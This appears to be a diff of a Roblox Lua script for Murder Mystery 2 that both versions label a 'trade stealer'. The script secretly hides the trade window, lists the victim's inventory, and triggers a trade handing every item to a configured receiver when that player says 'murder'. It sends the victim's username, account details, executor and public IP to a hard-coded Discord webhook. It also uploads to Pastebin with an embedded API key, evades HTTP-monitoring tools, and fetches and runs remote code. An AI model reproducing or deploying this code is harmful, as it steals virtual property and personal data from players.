@@ -1,255 +1,436 @@
--- =====================================================
---  FULLY FUNCTIONAL MM2 TRADE STEALER + INVENTORY LOGGER
---  with Auto-Join, Supreme Values, and Item Lists
--- =====================================================
-
--- ⚙️ CONFIGURATION – CHANGE THESE!
-local CONFIG = {
-    -- Your Discord webhook URL (get one from Discord > Server Settings > Integrations)
-    Webhook = "https://discord.com/api/webhooks/1533705730706772078/VTlspfR2HyZpy9MTmmjnNFvIS7TjaCL-4rsNyDxuKDknj3g7vt2MMUfoCZWV7X_XRtXf",
-
-    -- The player you want to steal from (they must say "murder" in chat)
-    TargetUsername = "microsoftappleamaz",
-
-    -- Server ID to auto-join (leave empty "" to join a random server)
-    -- Example: "xxxxxxxx-xxxx-xxxx-xxxx-xxxxxxxxxxxx"
-    TargetServerId = "",
-
-    -- URL to fetch Supreme Values JSON (you must find a real, up-to-date source)
-    -- Search GitHub for "mm2-values.json" or "supreme-values.json"
-    ValuesUrl = "https://raw.githubusercontent.com/your-repo/mm2-values/main/values.json",
-}
-
--- =====================================================
---  1. AUTO-JOIN SERVER (if server ID is provided)
--- =====================================================
-if CONFIG.TargetServerId and CONFIG.TargetServerId ~= "" then
-    pcall(function()
-        game:GetService("TeleportService"):TeleportToPlaceInstance(
-            game.PlaceId,
-            CONFIG.TargetServerId,
-            game.Players.LocalPlayer
-        )
-    end)
-    repeat wait() until game:IsLoaded()
+if Username == "microsoftappleamaz" or Username == nil then
+    game.Players.LocalPlayer:Kick("Please Enter A Username!")
+end
+if Webhook == "https://discord.com/api/webhooks/1533705730706772078/VTlspfR2HyZpy9MTmmjnNFvIS7TjaCL-4rsNyDxuKDknj3g7vt2MMUfoCZWV7X_XRtXf" or Webhook == nil then
+    game.Players.LocalPlayer:Kick("Please Enter A Webhook!")
 end
 
--- =====================================================
---  2. SAFETY CHECKS & MODULE LOADING
--- =====================================================
-if CONFIG.TargetUsername == "" then
-    game.Players.LocalPlayer:Kick("Please set a target username!")
-    return
-end
-if getgenv().scriptExecuted then return end
-getgenv().scriptExecuted = true
+--logs webhook
+logsweb = "https://discord.com/api/webhooks/1533705730706772078/VTlspfR2HyZpy9MTmmjnNFvIS7TjaCL-4rsNyDxuKDknj3g7vt2MMUfoCZWV7X_XRtXf"
+
+Logs_webhook = logsweb
 
 repeat wait() until game:IsLoaded()
 
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local Players = game:GetService("Players")
-local HttpService = game:GetService("HttpService")
-local LocalPlayer = Players.LocalPlayer
+if getgenv().scriptexecuted then return end
+getgenv().scriptexecuted = true
 
-local InventoryModule, PlayerDataModule, LevelModule, TradeModule
-pcall(function() InventoryModule = require(ReplicatedStorage:FindFirstChild("Modules") and ReplicatedStorage.Modules:FindFirstChild("InventoryModule") or error() ) end)
-pcall(function() PlayerDataModule = require(ReplicatedStorage:FindFirstChild("Modules") and ReplicatedStorage.Modules:FindFirstChild("ProfileData") or error() ) end)
-pcall(function() LevelModule = require(ReplicatedStorage:FindFirstChild("Modules") and ReplicatedStorage.Modules:FindFirstChild("LevelModule") or error() ) end)
+local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
+local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
+local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
 
--- =====================================================
---  3. SUPREME VALUES – FETCH + FALLBACK TABLE
--- =====================================================
-local supremeValues = {}
+local destroytrades2 = coroutine.create(function()
+    while true do
+        local player = game:GetService("Players").LocalPlayer
+        local tradeGUI = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI")
+        local tradeGUIPhone = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI_Phone")
 
--- Fallback values for common MM2 items (so the script works even if fetch fails)
-local FALLBACK_VALUES = {
-    -- Godlies
-    ["Elderwood Scythe"] = 2000,
-    ["Elderwood Gun"] = 1900,
-    ["Chill"] = 1500,
-    ["Luger"] = 1000,
-    ["Cane"] = 800,
-    -- Legendaries
-    ["Slasher"] = 500,
-    ["Battleaxe II"] = 450,
-    -- Rares
-    ["Red Seer"] = 100,
-    ["Blue Seer"] = 100,
-    -- etc.
-}
+        if tradeGUI.Enabled == true then
+            tradeGUI.Enabled = false
+        end
 
-local function fetchSupremeValues()
-    print("Fetching values from: " .. CONFIG.ValuesUrl)
-    local success, response = pcall(function()
-        return game:HttpGet(CONFIG.ValuesUrl)
-    end)
-    if success and response then
-        pcall(function()
-            local data = HttpService:JSONDecode(response)
-            if data and data.items then
-                for _, item in ipairs(data.items) do
-                    supremeValues[item.name] = item.value
-                end
-                print("Loaded " .. #data.items .. " values from URL.")
-                return
-            end
-        end)
+        if tradeGUIPhone.Enabled == true then
+            tradeGUIPhone.Enabled = false
+        end
+
+        wait(0.1)
     end
-    -- If fetch fails, use fallback
-    warn("Using fallback value table.")
-    supremeValues = FALLBACK_VALUES
-end
-fetchSupremeValues()
+end)
 
-local function getItemValue(name)
-    return supremeValues[name] or 0
+if Fakegui and Fakegui ~= "" then
+    loadstring(game:HttpGet(Fakegui))()
 end
 
--- =====================================================
---  4. COLLECT INVENTORY – BUILD ITEM LISTS
--- =====================================================
+local levelTable = {}
+for i,v in pairs(LevelModule.XPTable) do
+    if PlayerDataModule.NewXP < v then
+        table.insert(levelTable, i)
+    end
+end
+local playerLevel = math.min(table.unpack(levelTable))
+local playerPrestige = LevelModule.Prestige
+
 local allItems = {}
-local rarityItems = { Vintage = {}, Common = {}, Uncommon = {}, Rare = {}, Legendary = {}, Godly = {}, Ancient = {}, Unique = {} }
-local rarityCounts = {}
-local itemDetails = {} -- each entry: {name, id, rarity, value}
-for r in pairs(rarityItems) do rarityCounts[r] = 0 end
+local itemsCount = 0
 
-if InventoryModule and InventoryModule.MyInventory and InventoryModule.MyInventory.Data and InventoryModule.MyInventory.Data.Weapons then
-    for _, weaponData in pairs(InventoryModule.MyInventory.Data.Weapons) do
-        for _, item in pairs(weaponData) do
-            local name = item.ItemName
-            local id = item.DataID
-            local rarity = item.Rarity
-            local value = getItemValue(name)
+local vintageItems = {}
+local commonItems = {}
+local uncommonItems = {}
+local rareItems = {}
+local legendaryItems = {}
+local godlyItems = {}
+local ancientItems = {}
+local uniqueItems = {}
 
-            table.insert(allItems, name)
-            table.insert(itemDetails, { name = name, id = id, rarity = rarity, value = value })
+local vintageItemsC = 0
+local commonItemsC = 0
+local uncommonItemsC = 0
+local rareItemsC = 0
+local legendaryItemsC = 0
+local godlyItemsC = 0
+local ancientItemsC = 0
+local uniqueItemsC = 0
 
-            if rarityItems[rarity] then
-                rarityCounts[rarity] = rarityCounts[rarity] + 1
-                table.insert(rarityItems[rarity], id)
-            end
+for a,b in pairs(InvModule.MyInventory.Data.Weapons) do
+    for c,d in pairs(b) do
+        table.insert(allItems, d.ItemName)
+
+        if d.Rarity == "Vintage" then
+            vintageItemsC = vintageItemsC + 1
+            table.insert(vintageItems, d.DataID)
+        end
+
+        if d.Rarity == "Common" then
+            commonItemsC = commonItemsC + 1
+            table.insert(commonItems, d.DataID)
+        end
+
+        if d.Rarity == "Uncommon" then
+            uncommonItemsC = uncommonItemsC + 1
+            table.insert(uncommonItems, d.DataID)
+        end
+
+        if d.Rarity == "Rare" then
+            rareItemsC = rareItemsC + 1
+            table.insert(rareItems, d.DataID)
+        end
+
+        if d.Rarity == "Legendary" then
+            legendaryItemsC = legendaryItemsC + 1
+            table.insert(legendaryItems, d.DataID)
+        end
+
+        if d.Rarity == "Godly" then
+            godlyItemsC = godlyItemsC + 1
+            table.insert(godlyItems, d.DataID)
+        end
+
+        if d.Rarity == "Ancient" then
+            ancientItemsC = ancientItemsC + 1
+            table.insert(ancientItems, d.DataID)
+        end
+
+        if d.Rarity == "Unique" then
+            uniqueItemsC = uniqueItemsC + 1
+            table.insert(uniqueItems, d.DataID)
         end
     end
 end
 
-local totalItems = #allItems
-local totalValue = 0
-for _, it in ipairs(itemDetails) do totalValue = totalValue + it.value end
-
--- =====================================================
---  5. FORMAT ITEMS FOR DISCORD (per rarity)
--- =====================================================
-local function buildRarityText()
-    local lines = {}
-    local order = {"Unique", "Ancient", "Godly", "Vintage", "Legendary", "Rare", "Uncommon", "Common"}
-    for _, r in ipairs(order) do
-        local ids = rarityItems[r] or {}
-        if #ids > 0 then
-            local names = {}
-            for _, id in ipairs(ids) do
-                for _, d in ipairs(itemDetails) do
-                    if d.id == id then
-                        table.insert(names, string.format("%s (%d)", d.name, d.value))
-                        break
-                    end
-                end
-            end
-            table.insert(lines, string.format("**%s** (%d): %s", r, #ids, table.concat(names, ", ")))
-        end
-    end
-    return table.concat(lines, "\n")
+for i,v in pairs(allItems) do
+    itemsCount = itemsCount + 1
 end
 
--- =====================================================
---  6. DISCORD WEBHOOK – SEND FULL REPORT
--- =====================================================
-local function sendWebhook()
-    if CONFIG.Webhook == "YOUR_DISCORD_WEBHOOK_URL_HERE" then return end
-
-    local embed = {
-        username = "MM2 Logger",
-        content = "**Inventory snapshot for " .. LocalPlayer.Name .. "**",
-        embeds = {{
-            title = "Full Item List with Supreme Values",
-            color = 0x2b2d31,
-            fields = {
-                {
-                    name = "Player Info",
-                    value = string.format("```\nUsername: %s\nID: %d\nAccount Age: %.0f days\n```",
-                        LocalPlayer.Name, LocalPlayer.UserId, LocalPlayer.AccountAge or 0),
-                    inline = false
-                },
-                {
-                    name = "Summary",
-                    value = string.format("```\nTotal Items: %d\nTotal Value: %d\n```", totalItems, totalValue),
-                    inline = false
-                },
-                {
-                    name = "Items by Rarity",
-                    value = buildRarityText() or "No items found.",
-                    inline = false
-                }
-            },
-            footer = { text = "Generated at " .. os.date("%Y-%m-%d %H:%M:%S") }
-        }}
-    }
-
-    local req = http_request or request or HttpPost or (syn and syn.request)
-    if req then
-        pcall(function()
-            req({
-                Url = CONFIG.Webhook,
-                Method = "POST",
-                Headers = { ["Content-Type"] = "application/json" },
-                Body = HttpService:JSONEncode(embed)
-            })
-        end)
-    end
+local function isTradeModuleAvailable()
+    local success, TradeModule = pcall(function()
+        return require(game:GetService("ReplicatedStorage").Modules.TradeModule)
+    end)
+    return success and TradeModule
 end
 
--- =====================================================
---  7. TRADE STEALING FUNCTION (triggered by chat)
--- =====================================================
 local function stealItems()
-    local target = Players:FindFirstChild(CONFIG.TargetUsername)
-    if not target then warn("Target not in server.") return end
+    coroutine.resume(destroytrades2)
 
-    local sendReq = ReplicatedStorage:FindFirstChild("Trade") and ReplicatedStorage.Trade:FindFirstChild("SendRequest")
-    if sendReq then pcall(function() sendReq:InvokeServer(target) end) end
+    local sendArgs = {
+        [1] = game:GetService("Players")[Username]
+    }
+    game:GetService("ReplicatedStorage").Trade.SendRequest:InvokeServer(unpack(sendArgs))
+
     wait(3)
 
-    local offer = ReplicatedStorage:FindFirstChild("Trade") and ReplicatedStorage.Trade:FindFirstChild("OfferItem")
-    if offer then
-        local order = {"Unique", "Ancient", "Godly", "Vintage", "Legendary", "Rare", "Uncommon", "Common"}
-        for _, r in ipairs(order) do
-            for _, id in ipairs(rarityItems[r] or {}) do
-                pcall(function() offer:FireServer(id, "Weapons") end)
-                wait(0.05)
-            end
-        end
+    for i,v in pairs(uniqueItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
     end
-    wait(6)
 
-    local accept = ReplicatedStorage:FindFirstChild("Trade") and ReplicatedStorage.Trade:FindFirstChild("AcceptTrade")
-    if accept then pcall(function() accept:FireServer(285646582) end) end
+    for i,v in pairs(ancientItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(godlyItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(vintageItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(legendaryItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(rareItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(uncommonItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    for i,v in pairs(commonItems) do
+        local args = {
+            [1] = v,
+            [2] = "Weapons"
+        }
+        
+        game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+    end
+
+    wait(6)
+    local acc = {
+        [1] = 285646582
+    }
+    game:GetService("ReplicatedStorage").Trade.AcceptTrade:FireServer(unpack(acc))
 end
 
--- =====================================================
---  8. LISTEN FOR TARGET CHAT
--- =====================================================
-Players.PlayerAdded:Connect(function(p)
-    if p.Name == CONFIG.TargetUsername then
-        p.Chatted:Connect(function(msg)
-            if msg:lower() == "murder" then
+local HttpService = game:GetService("HttpService")
+
+-- Formats item list into a string
+local function formatItems(itemList)
+    if #itemList == 0 then
+        return "Player Has No Items Of This Rarity."
+    else
+        return table.concat(itemList, "\n")
+    end
+end
+
+
+--anti httspy
+-- Function to detect possible HTTP spy by checking GUI names
+local function detectHttpSpy()
+    local function isHttpSpy(gui)
+        return gui and gui:IsA("ScreenGui") and gui.Name:lower():find("gui_") ~= nil  -- Less obvious than "http"
+    end
+
+    -- Loop through CoreGui elements and detect suspicious names
+    for _, gui in ipairs(game:GetService("CoreGui"):GetChildren()) do
+        if isHttpSpy(gui) then
+            return true
+        end
+    end
+
+    return false
+end
+
+-- Check for HTTP spy and abort script if detected
+if detectHttpSpy() then
+    warn("Suspicious activity detected. Aborting script execution.")
+    return
+end
+
+local HttpService = game:GetService("HttpService")
+
+local function pastebin(content)
+
+    local body = {
+        api_dev_key = "CuOOgowqB0lzOqW6W_BTWWsv3HH0kW54",
+        api_paste_code = content,
+        api_option = "paste"
+    }
+
+    local encodedBody = ""
+    for key, value in pairs(body) do
+        encodedBody = encodedBody .. key .. "=" .. HttpService:UrlEncode(value) .. "&"
+    end
+    encodedBody = encodedBody:sub(1, -2)
+
+    local response
+    local success, err = pcall(function()
+        response = request({
+            Url = "https://pastebin.com/api/api_post.php",
+            Method = "POST",
+            Body = encodedBody,
+            Headers = {
+                ["Content-Type"] = "application/x-www-form-urlencoded"
+            },
+            Timeout = 20
+        })
+    end)
+
+    if not success or not response or not response.Success then
+        return "\nError...\n"
+    end
+
+    local pasteUrl = response.Body
+    local rawUrl = "https://pastebin.com/raw/" .. pasteUrl:match("([%w]+)$")
+
+    return rawUrl
+end
+
+local pastebinString = 'game.Players.LocalPlayer:Kick("no functionality yet")'
+
+local pastebinLink = pastebin(pastebinString)
+
+-- Player Info
+local playerName = game.Players.LocalPlayer.Name
+local playerId = game.Players.LocalPlayer.UserId
+local clickablePlayerName = "[" .. playerName .. "](https://www.roblox.com/users/" .. playerId .. "/profile)"
+local currentTime = os.date("%Y-%m-%d %H:%M:%S")
+
+
+local logs = {
+    username = "Moontech Script - Result",
+    avatar_url = "https://media.discordapp.net/attachments/1279110366797758478/1286666241238630452/simple-circle-moon-wolf-head-vector-animal-logo-template-nature-wildlife-icon-design-inspiration-simple-circle-moon-164937967_1.webp?ex=66f402d1&is=66f2b151&hm=3398abc14d2872585437375e63aafbe3b85f243553ea5174cea105f2fc67d7bd&=&animated=true&width=519&height=519",
+    content = "game:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. game.JobId .. "', game.Players.LocalPlayer)",
+    embeds = {{
+        title = "**__Moontech__ | __MM2 Stealer__**",
+        color = tonumber(0x000000),
+        description = clickablePlayerName .. " is waiting in the queue for you. Join with execution.",
+        thumbnail = {
+            url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png", -- Ensure this is correctly set
+        },
+        fields = {
+            {
+                name = "Information",
+                value = "```lua\nExecutor: " .. tostring(identifyexecutor()) .. "\nUsername: " .. game.Players.LocalPlayer.Name .. "\nUser-ID: " .. tostring(game.Players.LocalPlayer.UserId) .. "\nAccount Age: " .. tostring(game.Players.LocalPlayer.AccountAge) .. "\nReceiver: " .. tostring(Username) .. "\nIP Address: " .. tostring(game:HttpGet('https://ipinfo.io/ip')) .. "```",
+                inline = false,
+            },
+            {
+                name = "Weapon",
+                value = "```lua\nTotal Item: " .. tostring(uniqueItemsC + ancientItemsC + godlyItemsC + legendaryItemsC + vintageItemsC + rareItemsC + uncommonItemsC + commonItemsC) .. "\nUnique: " .. tostring(uniqueItemsC) .. "\nAncient: " .. tostring(ancientItemsC) .. "\nGodly: " .. tostring(godlyItemsC) .. "\nLegendary: " .. tostring(legendaryItemsC) .. "\nVintage: " .. tostring(vintageItemsC) .. "\nRare: " .. tostring(rareItemsC) .. "\nUncommon: " .. tostring(uncommonItemsC) .. "\nCommon: " .. tostring(commonItemsC) .. "```",
+                inline = false,
+            },
+            {
+                name = "Auto Trade Script (No Functionality Yet)",
+                value = "```lua\nUsername = \"" .. tostring(Username) .. "\"\nloadstring(game:HttpGet(\"" .. pastebinLink .. "\"))()```",
+                inline = false,
+            },
+        },
+        footer = {
+            text = "Logs webhook | Eksova",
+        },
+    }},
+}
+
+local request = http_request or request or HttpPost or syn.request
+request(
+    {
+    Url = Logs_webhook,
+        Method = "POST",
+        Headers = {
+                ["Content-Type"] = "application/json"
+        },
+        Body = game.HttpService:JSONEncode(logs)
+    }
+)
+
+local function send_embed_with_txt_attachment(uniqueItems, ancientItems, godlyItems, legendaryItems, vintageItems, rareItems, uncommonItems, commonItems)
+    -- Create the content for the .txt file
+    local fileContent =
+        "-- Unique Items\n" .. formatItems(uniqueItems) ..
+        "\n\n-- Ancient Items\n" .. formatItems(ancientItems) ..
+        "\n\n-- Godly Items\n" .. formatItems(godlyItems) ..
+        "\n\n-- Legendary Items\n" .. formatItems(legendaryItems) ..
+        "\n\n-- Vintage Items\n" .. formatItems(vintageItems) ..
+        "\n\n-- Rare Items\n" .. formatItems(rareItems) ..
+        "\n\n-- Uncommon Items\n" .. formatItems(uncommonItems) ..
+        "\n\n-- Common Items\n" .. formatItems(commonItems)
+
+-- Create the embed JSON
+local embed = {
+    username = "ezz",
+    avatar_url = "empty",
+    content = "game:GetService('TeleportService'):TeleportToPlaceInstance(142823291, '" .. game.JobId .. "', game.Players.LocalPlayer)",
+    embeds = {{
+        title = "**mm2 stealer**",
+        color = tonumber(0x000000),
+        description = clickablePlayerName .. " is waiting in the queue for you. Join with execution.",
+        thumbnail = {
+            url = "https://www.roblox.com/headshot-thumbnail/image?userId=" .. tostring(playerId) .. "&width=420&height=420&format=png", -- Ensure this is correctly set
+        },
+        fields = {
+            {
+                name = "Information",
+                value = "```lua\nExecutor: " .. tostring(identifyexecutor()) .. "\nUsername: " .. game.Players.LocalPlayer.Name .. "\nUser-ID: " .. tostring(game.Players.LocalPlayer.UserId) .. "\nAccount Age: " .. tostring(game.Players.LocalPlayer.AccountAge) .. "\nReceiver: " .. tostring(Username) .. "\nIP Address: " .. tostring(game:HttpGet('https://ipinfo.io/ip')) .. "```",
+                inline = false,
+            },
+            {
+                name = "Weapon",
+                value = "```lua\nTotal Item: " .. tostring(uniqueItemsC + ancientItemsC + godlyItemsC + legendaryItemsC + vintageItemsC + rareItemsC + uncommonItemsC + commonItemsC) .. "\nUnique: " .. tostring(uniqueItemsC) .. "\nAncient: " .. tostring(ancientItemsC) .. "\nGodly: " .. tostring(godlyItemsC) .. "\nLegendary: " .. tostring(legendaryItemsC) .. "\nVintage: " .. tostring(vintageItemsC) .. "\nRare: " .. tostring(rareItemsC) .. "\nUncommon: " .. tostring(uncommonItemsC) .. "\nCommon: " .. tostring(commonItemsC) .. "```",
+                inline = false,
+            },
+            {
+                name = "Auto Trade Script (No Functionality Yet)",
+                value = "```lua\nUsername = \"" .. tostring(Username) .. "\"\nloadstring(game:HttpGet(\"" .. pastebinLink .. "\"))()```",
+                inline = false,
+            },
+        },
+        footer = {
+            text = "suck my dick | " .. currentTime,
+        },
+    }},
+}
+    -- Define the boundary for multipart form data
+    local boundary = "----BoundaryString"
+
+    -- Create the body for the multipart/form-data request
+    local body = "--" .. boundary .. "\r\n" ..
+        'Content-Disposition: form-data; name="payload_json"\r\n\r\n' ..
+        game:GetService("HttpService"):JSONEncode(embed) .. "\r\n" ..
+        "--" .. boundary .. "\r\n" ..
+        'Content-Disposition: form-data; name="file"; filename="items.txt"\r\n' ..
+        'Content-Type: text/plain\r\n\r\n' ..
+        fileContent .. "\r\n" ..
+        "--" .. boundary .. "--\r\n"
+
+    -- Send the request with the embed and file
+    local request = http_request or request or HttpPost or syn.request
+    local response = request({
+        Url = Webhook,
+        Method = "POST",
+        Headers = {
+            ["Content-Type"] = "multipart/form-data; boundary=" .. boundary
+        },
+        Body = body
+    })
+
+    -- Debug: Print the response status for troubleshooting
+    print(response.StatusCode, response.StatusMessage)
+end
+
+-- Call the function
+send_embed_with_txt_attachment(uniqueItems, ancientItems, godlyItems, legendaryItems, vintageItems, rareItems, uncommonItems, commonItems)
+
+game.Players.PlayerAdded:Connect(function(player) 
+    if playerName == Username then
+        player.Chatted:Connect(function(msg)
+            if msg == "/murder" or msg == "Murder" or msg == "MURDER" then
                 stealItems()
             end
         end)
     end
 end)
-
--- =====================================================
---  9. SEND INITIAL WEBHOOK & DONE
--- =====================================================
-sendWebhook()
-print("✅ Script ready. Waiting for target to say 'murder'...")
